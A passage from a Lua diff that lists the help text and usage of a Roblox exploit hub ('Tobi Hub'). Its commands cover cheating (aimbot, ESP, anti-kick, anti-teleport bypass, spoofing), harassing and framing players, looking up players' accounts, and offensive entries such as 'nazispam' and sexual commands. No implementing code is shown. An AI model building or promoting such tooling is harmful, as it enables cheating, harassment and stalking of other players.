+	["sitwalk"] = "Sits your character but allows your character to move around.",
+	["freeze"] = "Freezes your character.",
+	["thaw"] = "()",
+	["goto"] = "Teleports your character to the player.",
+	["walkto"] = "Walks your character to the player.",
+	["unwalkto"] = "()",
+	["walktopos"] = "Walks your character to the position.",
+	["walktopart"] = "Walks your character to the part.",
+	["walktoclass"] = "Walks your character to the class.",
+	["refresh"] = "Respawns your character on the location of entering this command.",
+	["reset"] = "Resets your character.",
+	["savepos"] = "Saves your characters position.",
+	["loadpos"] = "()",
+	["platform"] = "Allows your character to walk on an invisible platform.",
+	["unplatform"] = "()",
+	["clicktp"] = "Press CTRL to teleport your character to your cursor.",
+	["clicktplimit"] = "Limits the distance you can teleport using clicktp.",
+	["unclicktplimit"] = "Resets your clicktp limit",
+	["infjump"] = "Allows you to infinitely go higher by pressing space.",
+	["uninfjump"] = "()",
+	["fly"] = "Allows your character to fly.",
+	["vehiclefly"] = "Allows your character to fly around in vehicles.",
+	["unfly"] = "()",
+	["flyspeed"] = "Changes fly speed.",
+	["rejoin"] = "Rejoins the game.",
+	["game"] = "Joins the GameID you stated in num.",
+	["reach"] = "Edits your tools size value.",
+	["boxreach"] = "Edits your tools size value in a box formation.",
+	["unreach"] = "()",
+	["noclip"] = "Allows your character to walk through anything",
+	["light"] = "Gives your character a light. (CLIENT SIDED)",
+	["unlight"] = "()",
+	["esp"] = "Shows where all the players are on your screen.",
+	["unesp"] = "()",
+	["aimbot"] = "Aims at the closest player to you (Left Ctrl to toggle).",
+	["unaimbot"] = "()",
+	["spectate"] = "Switches your camera view to the player you stated.",
+	["unspectate"] = "()",
+	["resetsaves"] = "Removes your current saves.",
+	["savesaves"] = "Saves a backup of your current saves.",
+	["ageprivate"] = "Says stated users Account Age privately.",
+	["agepublic"] = "Says stated users Account Age publicly.",
+	["idprivate"] = "Says stated users ID privately.",
+	["idpublic"] = "Says stated users ID publicly.",
+	["vrprivate"] = "Says stated users Virtual Reality System privately.",
+	["vrpublic"] = "Says stated users Virtual Reality System publicly.",
+	["nazispam"] = "Spams nazi signs in the chat.",
+	["unnazispam"] = "()",
+	["spam"] = "Spams the text you entered.",
+	["unspam"] = "()",
+	["pmspam"] = "Spams the text you entered in someones PM.",
+	["unpmspam"] = "()",
+	["spamspeed"] = "Changes the speed of the spam.",
+	["dicepublic"] = "Rolls a dice publicly.",
+	["diceprivate"] = "Rolls a dice privately.",
+	["numberpublic"] = "Calls a random number you stated between 2 numbers publicly.",
+	["numberprivate"] = "Calls a random number you stated between 2 numbers privately.",
+	["loadcustoms"] = "Lists custom scripts.",
+	["plugin"] = "Loads plugin that you stated.",
+	["find"] = "Locates where your stated user is using the ESP command.",
+	["unfind"] = "()",
+	["clickdelete"] = "Deletes any part you click on.",
+	["unclickdelete"] = "()",
+	["logs"] = "Logs all chats including whispers in a GUI.",
+	["time"] = "Lists the current time of this timezone.",
+	["removeforces"] = "Removes forces from your character.",
+	["audiologger"] = "Logs all audios it finds from players in a loop.",
+	["audiologgersave"] = "Saves all logged audios from audiologger.",
+	["antilag"] = "Attempts to minimize lag as much as possible best works with Graphics set to 1.",
+	["clear"] = "Deletes all hats and gears dropped into the workspace.",
+	["removeterrain"] = "Removes all terrain.",
+	["outputlarger"] = "Makes an output-larger.",
+	["compliment"] = "Compliments player",
+	["roast"] = "Roasts player",
+	["singinfo"] = "Lists how to make your own song compatible with sing command.",
+	["sing"] = "Makes your character sing a song (Presets: genocide/animethighs/evilfantasy/$harkattack/introversion/lucy/tyler/methhead/superfuntime/haha/diamonds)",
+	["deletepos"] = "Deletes specified waypoint.",
+	["clearpos"] = "Clears all waypoints.",
+	["gotopos"] = "Modifies how and where you tp to the character.",
+	["autokey"] = "Auto key presses the key you enter (SYNAPSE ONLY).",
+	["unautokey"] = "()",
+	["swimwalk"] = "Allows you to swim on land.",
+	["instances"] = "Shows you how many instances are in the game.",
+	["loadcustomsclr"] = "Clears all loadcustoms.",
+	["iq"] = "Shows players IQ (RANDOM).",
+	["players"] = "Lists players in your game.",
+	["freereach"] = "Allows you to control reach freely.",
+	["jobid"] = "Shows the JobID of your current game useful for rejoining later on.",
+	["massage"] = "Shows all players ages.",
+	["gearhat"] = "Makes your gears into hats.",
+	["bypass"] = "Enables in-chat bypass",
+	["unbypass"] = "Disables in-chat bypass",
+	["emote"] = "Plays the emote you enter by name (R15 ONLY).",
+	["spotify"] = "Loads spotify presence.",
+	["chatframe"] = "Forces player to chat something so you can frame them (CLIENT SIDED).",
+	["forcebubblechat"] = "Forces bubble chat to appear for players chatting (CLIENT SIDED).",
+	["unforcebubblechat"] = "()",
+	["itemesp"] = "Creates ESP's for in-game items as best as possible.",
+	["unitemesp"] = "()",
+	["setdiscord"] = "Put your discord name in here for use of the command saydiscord.",
+	["saydiscord"] = "Says your discord name in chat.",
+	["removecustombodyparts"] = "Removes custom body parts set by games.",
+	["insane"] = "Makes your character spas out. (R6 ONLY)",
+	["hotkeyaimbot"] = "Changes your hotkey for activating aimbot.",
+	["hotkeyesp"] = "Changes your hotkey for activating ESP.",
+	["admindetect"] = "Detects admins in the game (If the game has HDAdmin do ;admins before running the command)(SUPPORTS: HD/KOHLS)",
+	["streamermode"] = "Hides all names in games (Suitable for streamers or people showcasing Tobi Hub <3).",
+	["permflyspeed"] = "Fly speed is set to this every time you fly.",
+	["loopgoto"] = "Loop teleports to the player.",
+	["unloopgoto"] = "()",
+	["dupegears"] = "Dupes tools until it reaches the set amount.",
+	["permwalkspeed"] = "Walk speed is set to this every time you use walkspeed.",
+	["permjumppower"] = "Jump power is set to this every time you use jumppower.",
+	["permhipheight"] = "Hip height is set to this every time you use hipheight.",
+	["permgravity"] = "Gravity is set to this every time you use gravity.",
+	["gotobp"] = "Teleports to a player while bypassing any anti-teleport.",
+	["mute"] = "Mutes players sounds in a loop including radios.",
+	["unmute"] = "()",
+	["vgoto"] = "Teleports to a player while in a vehicle.",
+	["hotkeynew"] = "Adds a new hotkey to the list of hotkeys that are activated when you press the keybind.",
+	["hotkeys"] = "Allows you to add hotkeys.",
+	["hotkeydel"] = "Deletes a hotkey in the hotkeys list.",
+	["hotkeysclr"] = "Clears the hotkeys.",
+	["changestyle"] = "Changes the style of your Tobi Hub refer to csinfo for more info on this command.",
+	["csinfo"] = "Lists info about changestyle/cs.",
+	["chat"] = "Forces you to chat whatever you put in str (Bypasses any mute).",
+	["curvetools"] = "Curves your tools.",
+	["spiraltools"] = "Spirals your tools.",
+	["toggleconfly"] = "Toggles if your fly starts again after a reset.",
+	["lagchat"] = "Lags chat using _'s.",
+	["trollchat"] = "Picks a random trolly/ annoying chat.",
+	["unbodypositionwalkspeed"] = "()",
+	["removegears"] = "Removes all your tools.",
+	["unclicktp"] = "()",
+	["unswimwalk"] = "()",
+	["unlagchat"] = "()",
+	["playerstalker"] = "Loads PlayerStalker GUI.",
+	["clip"] = "()noclip",
+	["orbit"] = "Orbits a player.",
+	["closeorbit"] = "Close orbits a player.",
+	["unorbit"] = "()",
+	["suggestions"] = "Turns CMD suggestions on or off.",
+	["clientbring"] = "Brings user to you (CLIENT SIDED).",
+	["unclientbring"] = "()",
+	["bring"] = "Brings the player to you (NEED A HAT AND TOOL).",
+	["kill"] = "Kills the player (NEED A HAT AND TOOL).",
+	["give"] = "Gives the player your tool.",
+	["using"] = "Specifies that you are using Tobi Hub. <3",
+	["playercases"] = "Lists player cases you can use in your second argument.",
+	["coronavirus"] = "Provides information about coronavirus using an API.",
+	["joindateprivate"] = "Shows players join date privately.",
+	["autoobby"] = "Allows you to complete an obby without pressing spacebar.",
+	["unautoobby"] = "()",
+	["joindatepublic"] = "Shows players join date publicly.",
+	["ppsize"] = "Shows players PP size. (RANDOM)",
+	["gaysize"] = "Shows how gay a player is. (RANDOM)",
+	["matchmake"] = "Shows how much of a match 2 players are. (RANDOM)",
+	["height"] = "Shows how tall a player is. (RANDOM)",
+	["grabtools"] = "Grabs tools that enter workspace.",
+	["ungrabtools"] = "()",
+	["earrape"] = "Plays all sounds in workspace.",
+	["respectfiltering"] = "Checks if respect filtering is enabled or disabled.",
+	["removefog"] = "Removes fog.",
+	["clientfreeze"] = "Freezes player on client.",
+	["unclientfreeze"] = "()",
+	["refreshdead"] = "Refreshes your character when death occurs.",
+	["unrefreshdead"] = "()",
+	["avatar"] = "Shows UserId's avatar.",
+	["statistics"] = "Shows your most used commands.",
+	["grabip"] = "Grabs a fake IP designed to scare the player (RANDOM).",
+	["enablereset"] = "Force enables the reset button incase a game has disabled it.",
+	["disablereset"] = "Disables the reset button.",
+	["massjoindate"] = "Shows all players joindates.",
+	["loop"] = "Loops command with arguments.",
+	["unloop"] = "()",
+	["savetools"] = "Saves tools.",
+	["loadtools"] = "Loads tools.",
+	["hotkeyfly"] = "Saves a toggle for fly.",
+	["hotkeyxray"] = "Saves a toggle for x-ray",
+	["animsync"] = "Syncs anim with player if caller is /e or .e",
+	["unanimsync"] = "()",
+	["clicktphotkey"] = "Changes the hotkey for clicktp.",
+	["permspamspeed"] = "Changes the perm spam speed.",
+	["massid"] = "Shows all players IDs.",
+	["fps"] = "Shows your FPS.",
+	["whisperlogs"] = "Logs any whispers specifically.",
+	["playerlogs"] = "Logs messages by player specifically.",
+	["rejoindiff"] = "Rejoins but takes you to a differnt server (Server Hopper).",
+	["antikick"] = "Stops you from being kicked.",
+	["servers"] = "Lists servers.",
+	["streamsnipe"] = "Streamsnipes a user.",
+	["listentercmds"] = "Lists enter cmds.",
+	["listhotkeys"] = "Lists hotkeys.",
+	["gametime"] = "Shows your current elapsed time in game.",
+	["hotkeynoclip"] = "Adds a hotkey for noclip.",
+	["enabledrops"] = "Enables tools dropping features.",
+	["disabledrops"] = "Disables tools dropping features.",
+	["novoid"] = "Stops you from being voided.",
+	["yesvoid"] = "()",
+	["truesight"] = "Shows invisible objects.",
+	["untruesight"] = "()",
+	["disableplayer"] = "Removes a player from your client.",
+	["enableplayer"] = "Brings back a player on your client.",
+	["gotopart"] = "Teleports your character to the part.",
+	["clientbringpart"] = "Brings part to you.",
+	["clientdeletepart"] = "Deletes part.",
+	["copyoutput"] = "Copies output.",
+	["copypath"] = "Copies parts path.",
+	["outputbind"] = "Changes output bind.",
+	["boobsize"] = "Tells you the size of players boobs.",
+	["clearoutput"] = "Cleared output.",
+	["gotospawn"] = "Teleports you to a spawn point.",
+	["clearwaves"] = "Clears waves on your client.",
+	["calmwaves"] = "Calms waves on your client.",
+	["fov"] = "Changes FOV.",
+	["mousesensitivity"] = "Changes mouse sensitivity.",
+	["volume"] = "Changes Master Volume.",
+	["graphics"] = "Changes Master Graphics.",
+	["freecam"] = "Activates freecam.",
+	["unfreecam"] = "()",
+	["reload"] = "Reloads Tobi Hub.",
+	["backpack"] = "Lists tools in players backpack.",
+	["partesp"] = "Shows all items that have the name or the class of what you enter.",
+	["unpartesp"] = "()",
+	["animspeed"] = "Speeds up animations (works best with .loop).",
+	["noprompt"] = "Stops games from pushing purchase prompts.",
+	["yesprompt"] = "()",
+	["rappu"] = "Shows players RAP publicly.",
+	["rappr"] = "Shows players RAP privately.",
+	["removeunanchored"] = "Destroys unanchored parts (works best with .loop).",
+	["retard"] = ".juicewrld but better",
+	["unretard"] = "()",
+	["nocommands"] = "Disables all commands.",
+	["yescommands"] = "()",
+	["backpackplay"] = "Backpack plays your sound.",
+	["unbackpackplay"] = "()",
+	["weed"] = "420.",
+	["noguis"] = "Disables player GUIs.",
+	["yesguis"] = "()",
+	["guitruesight"] = "Shows you hidden GUIs.",
+	["unguitruesight"] = "()",
+	["freecamspeed"] = "Changes speed of freecam.",
+	["permfreecamspeed"] = "Changes perm speed of freecam.",
+	["nobillboardguis"] = "Deletes all billboard guis.",
+	["yesbillboardguis"] = "()",
+	["grippos"] = "Changes tools grip.",
+	["shiftwalkspeed"] = "If pressing shift your walkspeed will change.",
+	["unshiftwalkspeed"] = "()",
+	["animationsteal"] = "Copies a players animations.",
+	["unanimationsteal"] = "()",
+	["nohurtoverlay"] = "Turns off hurt overlay/animation.",
+	["yeshurtoverlay"] = "()",
+	["gotofreecam"] = "Teleports your character to freecams current position.",
+	["restorelocalscripts"] = "Restores local scripts.",
+	["newaudios"] = "Lists newest audio IDs uploaded to roblox.",
+	["removecustomnametag"] = "Removes custom nametag if the game gives it to you.",
+	["stubby"] = "Makes you stubby.",
+	["timedcmd"] = "Runs a command after the given amount of time.",
+	["depth"] = "Changes your depth of field.",
+	["undepth"] = "()",
+	["cinematic"] = "Enables cinematic mode.",
+	["uncinematic"] = "()",
+	["atmosphere"] = "Changes atmosphere of your game.",
+	["unatmosphere"] = "()",
+	["removefx"] = "Removes all FX.",
+	["chaos"] = "Executes a random command every 5 seconds.",
+	["unchaos"] = "()",
+	["funfact"] = "Grabs a funfact from an API.",
+	["antifling"] = "Nocollides other players to avoid being flung in any way.",
+	["cmdinfo"] = "Lists command info seperately.",
+	["simulationradius"] = "Changes simulation radius (MAY BREAK SCHAT AND SUSERS).",
+	["grabunanchored"] = "Updates unanchored parts.",
+	["clearunanchored"] = "()",
+	["spinunanchored"] = "Spins unanchored parts around your character.",
+	["unspinunanchored"] = "()",
+	["randomcmd"] = "Executes a random command.",
+	["replayintro"] = "Replays intro.",
+	["masscmd"] = "Executes multiple commands at once.",
+	["mass"] = "Loops player arguments on command.",
+	["touchinterests"] = "Fires touch interests.",
+	["singletouchinterest"] = "Fires touch interest.",
+	["clickdetectors"] = "Fires click detectors.",
+	["singleclickdetector"] = "Fires click detector.",
+	["gotoclass"] = "Teleports player to a part in that class.",
+	["playingaudios"] = "Tells you the currently playing audios.",
+	["testaudio"] = "Tests audio out for you.",
+	["stopdupegears"] = "()",
+	["stopsing"] = "()",
+	["tracers"] = "Traces players using Drawing API.",
+	["untracers"] = "()",
+	["directjoin"] = "Directly joins the GUID in question.",
+	["irltime"] = "Sets the game time to your irl time.",
+	["tabs"] = "Turns tabs on or off.",
+	["changetab"] = "Changes a tab from 1-9.",
+	["debugging"] = "Allows error showing on commands.",
+	["runafter"] = "Makes Tobi Hub automatically re-execute on rejoin.",
+	["removeinchar"] = "Removes whatever you state from character.",
+	["unsitwalk"] = "()",
+	["setbackunanchored"] = "Sets back all unanchored parts to original positions.",
+	["cutmuteloop"] = "Cuts your mute loops.",
+	["supermute"] = "Mutes everyone and the game.",
+	["unsupermute"] = "()",
+	["robloxqtversion"] = "Shows Roblox Studios current version.",
+	["teleportstring"] = "Sends a formatted version of your current teleport info.",
+	["copyoutputlarger"] = "Copies current output larger.",
+	["friend"] = "Sends friend request to player in your lobby.",
+	["autorejoin"] = "Turns auto rejoin on or off.",
+	["onjoin"] = "Runs a command on player join.",
+	["unonjoin"] = "()",
+	["onleave"] = "Runs a command on player leave.",
+	["unonleave"] = "()",
+	["freegotobp"] = "Freely bypass teleports to the set position.",
+	["gotobppart"] = "Bypass telports to part.",
+	["gotobpspawn"] = "Bypass telports to spawn.",
+	["freegoto"] = "Freely teleports to the set position.",
+	["billboardmaxdistance"] = "Sets all billboards distance to the max.",
+	["unbillboardmaxdistance"] = "()",
+	["billboardtruesight"] = "Turns on billboard truesight.",
+	["unbillboardtruesight"] = "()",
+	["surfaceguitruesight"] = "Turns on surface gui truesight.",
+	["unsurfaceguitruesight"] = "()",
+	["clickdetectormaxdistance"] = "Sets clickdetector distance to the max.",
+	["unclickdetectormaxdistance"] = "()",
+	["gotobpclass"] = "Bypass teleports to class.",
+	--["hatgiverspam"] = "Spams hat givers and drops hats if there are any.",
+	["fakelag"] = "Simulates fake network lag.",
+	["unfakelag"] = "()",
+	["hitboxes"] = "Shows you all hitboxes.",
+	["unhitboxes"] = "()",
+	["animdata"] = "Shows you information about your current animations.",
+	["unanimdata"] = "()",
+	["anticheat"] = "Sets anticheat variables on or off.",
+	["anticheats"] = "Lists anticheat variables.",
+	["unfriend"] = "()",
+	["cutbackpackplayloop"] = "Cuts backpackplay loops that are running.",
+	["freecamgoto"] = "Teleports freecam to a player.",
+	["vnoclip"] = "Turns on vehicle noclip.",
+	["vclip"] = "()",
+	["freecamfreegoto"] = "Teleports freecam to pos.",
+	["freecamgotopart"] = "Teleports freecam to part.",
+	["audiotp"] = "Teleports audio pos to num.",
+	["memory"] = "Shows you your current memory usage.",
+	["uncleanfling"] = "()",
+	["loadbpppos"] = "Bypass teleports to waypoint.",
+	["notoolanim"] = "Removes tool animations.",
+	["play"] = "Plays audios in all boomboxes.",
+	["attachmenttruesight"] = "Shows all attachments.",
+	["unattachmenttruesight"] = "()",
+	["autoplatform"] = "Automatically creates a platform when you walk off a part.",
+	["unautoplatform"] = "()",
+	["quickexit"] = "Quickly leaves the game.",
+	["vfreegoto"] = "Teleports vehicle freely.",
+	["vgotopart"] = "Teleports vehicle to part.",
+	["vgotoclass"] = "Teleports vehicle to class.",
+	["vloadpos"] = "Teleports vehicle to waypoint.",
+	["robloxversion"] = "Shows you the version of Roblox you are on.",
+	["freecamloadpos"] = "Teleports freecam to waypoint.",
+	["rejoinrefresh"] = "Rejoins and places you back at the spot you were at.",
+	["backpackplay"] = "Loop plays plrs audio to stop muting.",
+	["unbackpackplay"] = "()",
+	["migratesaves"] = "Migrates save files/backups to Tobi-Hub.lua.",
+	["resetguipos"] = "Resets GUI position.",
+	["loopfling"] = "Loop flings player.",
+	["unloopfling"] = "()",
+	["nomouse"] = "Disables mouse icon.",
+	["yesmouse"] = "()",
+	["futurelighting"] = "Changes lighting to future.",
+	["unfuturelighting"] = "()",
+	["removelefthand"] = "Removes left hand.",
+	["removerighthand"] = "Removes right hand.",
+	["removeleftfoot"] = "Removes left foot.",
+	["removerightfoot"] = "Removes right floor.",
+	["removerightlowerarm"] = "Removes right lower arm.",
+	["removeleftlowerarm"] = "Removes left lower arm.",
+	["removerightlowerleg"] = "Removes right lower leg.",
+	["removeleftlowerleg"] = "Removes left lower leg.",
+	["nonick"] = "Blocks nicknames and shows real names.",
+	["yesnick"] = "()",
+	["appearanceidpublic"] = "Publicly shows the character appearance id of player.",
+	["appearanceidprivate"] = "Privately shows the character appearance id of player.",
+	["nilgoto"] = "Teleports to player while in nil.",
+	["nilfreegoto"] = "Freely teleports to position while in nil.",
+	["nilgotopart"] = "Teleports to part while in nil.",
+	["nilgotoclass"] = "Teleports to class while in nil.",
+	["removeinworkspace"] = "Removes part in workspace.",
+	["listnil"] = "Lists nil instances.",
+	["removeinnil"] = "Removes part in nil instances.",
+	["noclaim"] = "Stops you from being network claimed.",
+	["yesclaim"] = "()",
+	["destroyheight"] = "Sets fallen parts destroy height.",
+	["nameesp"] = "Runs ESP with only names.",
+	["unnameesp"] = "()",
+	["spectatepart"] = "Views part.",
+	["rejoinexecute"] = "Rejoins and re-executes Tobi Hub once.",
+	["multispam"] = "Spams strings seperated by commas.",
+	["logspam"] = "Spams any chat loggers without showing in chat.",
+	["unlogspam"] = "()",
+	["logchat"] = "Sends message to any chat loggers without showing in chat.",
+	["removeroot"] = "Removes characters HumanoidRootPart.",
+	["rejoinrefreshexecute"] = "Rejoins and places your character in the original spot and executes.",
+	["nofall"] = "Prevents you from ragdolling.",
+	["yesfall"] = "()",
+	["nofallbp"] = "Prevents you from ragdolling.",
+	["yesfallbp"] = "()",
+	["fixbubblechat"] = "Fixes the bubblechat being cut off.",
+	["unfixbubblechat"] = "()",
+	["darkbubbles"] = "Makes bubblechat dark themed.",
+	["undarkbubbles"] = "()",
+	["combo"] = "Runs a chain of commands together.",
+	["combos"] = "Lists combos.",
+	["combonew"] = "Creates a new combo.",
+	["combodel"] = "Removes a combo.",
+	["combosclr"] = "Clears all combos.",
+	["hd"] = "HD Admin hook.",
+	["colourbubbles"] = "Gives you coloured chat bubbles to your custom.",
+	["uncolourbubbles"] = "()",
+	["kohls"] = "Kohls Admin hook.",
+	["creatoridpublic"] = "Publicly shows the creatorid of the game.",
+	["creatoridprivate"] = "Privately showws the creatorid of the game.",
+	["creatorid"] = "Sets your ID's to the creators.",
+	["transparentbubbles"] = "Gives you transparent chat bubbles.",
+	["untransparentbubbles"] = "()",
+	["disableshiftlock"] = "()",
+	["robloxfromdiscordid"] = "Gets roblox account from discord id.",
+	["nilchatcmds"] = "Makes Tobi Hub chat commands not appear on chat.",
+	["unnilchatcmds"] = "()",
+	["thirdperson"] = "Sets your camera to third person.",
+	["firstperson"] = "Sets your camera to first person.",
+	["xraycamera"] = "Allows your camera to look through walls.",
+	["unxraycamera"] = "()",
+	["retardchat"] = "Retards your chat on message posting.",
+	["unretardchat"] = "()",
+	["scriptusers"] = "Shows people currently using Tobi Hub.",
+	["noshow"] = "Allows you to appear off .scriptusers.",
+	["reverse"] = "Allows you to reverse your HumanoidRootParts CFrame.",
+	["maxslopeangle"] = "Changes your MaxSlopeAngle.",
+	["permmaxslopeangle"] = "Permanently changes your MaxSlopeAngle.",
+	["defaultmaxslopeangle"] = "Sets your MaxSlopeAngle to default.",
+	["notouch"] = "Stops touch interests from being fired.",
+	["yestouch"] = "()",
+	["badgesnipe"] = "Snipes a users game by badges earnt.",
+	["viewserver"] = "Allows you to see players in another server.",
+	["chatprivacypublic"] = "Says a users chat privacy mode publicly.",
+	["chatprivacyprivate"] = "Says a users chat privacy mode privately.",
+	["chatprivacy"] = "Sets your chat privacy.",
+	["masschatprivacy"] = "Says everyones chat privacy.",
+	["hotkeyplatformflytoggle"] = "Hotkey for pfly toggle.",
+	["hotkeyplatformflyhold"] = "Hotkey for pfly hold.",
+	["hotkeysitflytoggle"] = "Hotkey for sfly toggle.",
+	["hotkeysitflyhold"] = "Hotkey for sfly hold.",
+	["unplatformfly"] = "()",
+	["platformfly"] = "Allows you to fly with a platform.",
+	["unsitfly"] = "()",
+	["sitfly"] = "Allows you to fly while sitting.",
+	["hotkeyflyhold"] = "Fly, but only when held.",
+	["cameraoffset"] = "Changes the offset of your camera.",
+	["norotate"] = "Stops rotation of the body.",
+	["yesrotate"] = "()",
+	["outofbody"] = "Allows you to walk around like a normal character, out of body.",
+	["drawingnew"] = "Uses a lua drawing library instead of your exploits.",
+	["drawingold"] = "Uses your exploits drawing api if it has one.",
+	["nomessages"] = "Stops messages from being sent (HD,Instances).",
+	["yesmessages"] = "()",
+	["removecmd"] = "Removes command from your Tobi Hub temporarily.",
+	["spoofgrouprole"] = "Spoofs group role (only works on client scripts).",
+	["unspoofgrouprole"] = "()",
+	["nogameteleport"] = "Stops you from teleporting to other games (only works on client scripts).",
+	["yesgameteleport"] = "()",
+	["parttracers"] = "Enables tracers on parts.",
+	["unparttracers"] = "()",
+	["lookat"] = "Makes your character stare at player.",
+	["unlookat"] = "()",
+	["spoofclientid"] = "Spoofs your clientid to whatever you want.",
+	["randomspoofclientid"] = "Spoofs your clientid to a random set.",
+	["unspoofclientid"] = "()",
+	["cleanhats"] = "Cleans up all hats in workspace.",
+	["smartchat"] = "Punctuates your chat messages.",
+	["unsmartchat"] = "()",
+	["xboxtagpublic"] = "Shows you the users xbox gamertag if they are using xbox publicly.",
+	["xboxtagprivate"] = "Shows you the users xbox gamertag if they are using xbox privately.",
+	["massxboxtag"] = "Shows everyones xbox gamertag if they are using xbox.",
+	["followedintopublic"] = "Shows if user followed someone into game publicly.",
+	["followedintoprivate"] = "Shows if user followed someone into game privately.",
+	["massfollowedinto"] = "Shows everyones user that followed someone into game.",
+	["notifyfollowed"] = "Notifies you if someone follows you into game through your profile.",
+	["unnotifyfollowed"] = "()",
+	["replicateanim"] = "Replicates animation id and plays it. (CREDIT: RIPTXDE)",
+	["replicateanimspeed"] = "Changes speed of replicated animation.",
+	["spooffps"] = "Spoofs your fps to whatever you want.",
+	["spoofping"] = "Spoofs your ping to whatever you want.",
+	["spoofmemory"] = "Spoofs your memory to whatever you want.",
+	["antiwindowafk"] = "Stops the game from AFKing you when you unfocus your window.",
+	["unantiwindowafk"] = "()",
+	["clearcharacter"] = "Clears your character appearance.",
+	["discord"] = "Sets your clipboard to a CMD-X discord invite.",
+	["alias"] = "Creates a custom alias for a command (can not replace commands)",
+	["delalias"] = "Removes a custom alias",
+	["aliases"] = "Lists custom aliases",
+}
+CMDS.usage = {
+	["promptnew"] = "(str/name)",
+	["prefixnew"] = "(str)",
+	["hotkeyopen"] = "(str)",
+	["hotkeyfocus"] = "(str)",
+	["entercmdnew"] = "(str)",
+	["entercmddel"] = "(str)",
+	["eightballpu"] = "(str)",
+	["eightballpr"] = "(str)",
+	["friendjoin"] = "(friend name)",
+	["support"] = "(CB / COPY)",
+	["walkspeed"] = "(num)",
+	["jumppower"] = "(num)",
+	["hipheight"] = "(num)",
+	["gravity"] = "(num)",
+	["bodypositionwalkspeed"] = "(num)",
+	["banlands"] = "(plr)",
+	["glue"] = "(plr)",
+	["fling"] = "(plr)",
+	["annoy"] = "(plr)",
+	["plague"] = "(name)",
+	["parts"] = "(name)",
+	["animation"] = "(num1) (num2)",
+	["animpack"] = "(animation)",
+	["spin"] = "(num)",
+	["facefuck"] = "(plr)",
+	["facefuckanim"] = "(plr)",
+	["piggyback"] = "(plr)",
+	["fuck"] = "(plr)",
+	["follow"] = "(plr)",
+	["math"] = "(num) (+ / - / / / *) (num)",
+	["switchteam"] = "(str)",
+	["messagebox"] = "(str)",
+	["output"] = "(str)",
+	["position"] = "(CB / COPY)",
+	["audiolog"] = "(plr) (CB / COPY)",
+	["remind"] = "(num) (h / m / s) (str)",
+	["goto"] = "(plr)",
+	["walkto"] = "(plr)",
+	["walktopos"] = "(x | y | z)",
+	["walktopart"] = "(part)",
+	["walktoclass"] = "(class)",
+	["savepos"] = "(str)",
+	["loadpos"] = "(str)",
+	["flyspeed"] = "(num)",
+	["game"] = "(num)",
+	["reach"] = "(num)",
+	["boxreach"] = "(num)",
+	["light"] = "(num)",
+	["aimbot"] = "(Team / FFA)",
+	["whitelist"] = "(plr)",
+	["unwhitelist"] = "(plr)",
+	["spectate"] = "(plr)",
+	["ageprivate"] = "(plr)",
+	["agepublic"] = "(plr)",
+	["idprivate"] = "(plr)",
+	["idpublic"] = "(plr)",
+	["vrprivate"] = "(plr)",
+	["vrpublic"] = "(plr)",
+	["profileinfo"] = "(plr)",
+	["spam"] = "(str)",
+	["pmspam"] = "(plr) (str)",
+	["spamspeed"] = "(num)",
+	["numberpublic"] = "(num1) (num2)",
+	["numberprivate"] = "(num1) (num2)",
+	["plugin"] = "(name)",
+	["find"] = "(plr)",
+	["unfind"] = "(plr)",
+	["time"] = "(timezone)",
+	["outputlarger"] = "(str)",
+	["compliment"] = "(plr)",
+	["roast"] = "(plr)",
+	["sing"] = "(link / preset)",
+	["deletepos"] = "(str)",
+	["gotopos"] = "(behind / infront / left / right / above / under)",
+	["autokey"] = "(key)",
+	["iq"] = "(plr)",
+	["freereach"] = "(num) (num) (num)",
+	["emote"] = "(id)",
+	["chatframe"] = "(plr/str)",
+	["setdiscord"] = "(str)",
+	["saydiscord"] = "(cb/copy)",
+	["hotkeyaimbot"] = "(key)",
+	["hotkeyesp"] = "(key)",
+	["permflyspeed"] = "(num)",
+	["loopgoto"] = "(plr)",
+	["dupegears"] = "(num)",
+	["permwalkspeed"] = "(num)",
+	["permjumppower"] = "(num)",
+	["permhipheight"] = "(num)",
+	["permgravity"] = "(num)",
+	["gotobp"] = "(plr)",
+	["unmute"] = "(plr/all/others)",
+	["vgoto"] = "(plr)",
+	["hotkeynew"] = "(key) (cmd)",
+	["hotkeydel"] = "(cmd)",
+	["changestyle"] = "(style)",
+	["chat"] = "(str)",
+	["toggleconfly"] = "(on / off)",
+	["orbit"] = "(plr)",
+	["closeorbit"] = "(plr)",
+	["suggestions"] = "(on / off)",
+	["clientbring"] = "(plr)",
+	["bring"] = "(plr)",
+	["kill"] = "(plr)",
+	["give"] = "(plr)",
+	["coronavirus"] = "(country (OPTIONAL))",
+	["joindateprivate"] = "(plr)",
+	["joindatepublic"] = "(plr)",
+	["ppsize"] = "(plr)",
+	["gaysize"] = "(plr)",
+	["matchmake"] = "(plr) (plr2)",
+	["height"] = "(plr)",
+	["clientfreeze"] = "(plr)",
+	["unclientfreeze"] = "(plr)",
+	["avatar"] = "(name)",
+	["grabip"] = "(plr)",
+	["loop"] = "(str)",
+	["hotkeyfly"] = "(key)",
+	["hotkeyxray"] = "(key)",
+	["animsync"] = "(plr)",
+	["clicktphotkey"] = "(key)",
+	["permspamspeed"] = "(num)",
+	["playerlogs"] = "(plr)",
+	["rejoindiff"] = "(any, fast, smallest, largest)",
+	["streamsnipe"] = "(name) (gameid / this)",
+	["hotkeynoclip"] = "(key)",
+	["disableplayer"] = "(plr)",
+	["enableplayer"] = "(plr)",
+	["gotopart"] = "(part)",
+	["clientbringpart"] = "(part)",
+	["clientdeletepart"] = "(part)",
+	["copyoutput"] = "(start / break)",
+	["copypath"] = "(part)",
+	["outputbind"] = "(chat / default)",
+	["boobsize"] = "(plr)",
+	["fov"] = "(num)",
+	["mousesensitivity"] = "(1 - 10)",
+	["volume"] = "(0 - 1)",
+	["graphics"] = "(1 - 10)",
+	["backpack"] = "(plr)",
+	["partesp"] = "(name / class) (item)",
+	["animspeed"] = "(num)",
+	["rappu"] = "(plr)",
+	["rappr"] = "(plr)",
+	["freecamspeed"] = "(num)",
+	["permfreecamspeed"] = "(num)",
+	["grippos"] = "(num) (num) (num)",
+	["shiftwalkspeed"] = "(num)",
+	["newaudios"] = "(amount)",
+	["timedcmd"] = "(secs) (command) (works with .loop)",
+	["depth"] = "(num)",
+	["atmosphere"] = "(num)",
+	["cmdinfo"] = "(cmd)",
+	["grabunanchored"] = "(model)",
+	["spinunanchored"] = "(offset)",
+	["masscmd"] = "(cmd) (cmd) ...",
+	["mass"] = "(cmd)",
+	["touchinterests"] = "(model)",
+	["singletouchinterest"] = "(name)",
+	["clickdetectors"] = "(model)",
+	["singleclickdetector"] = "(name)",
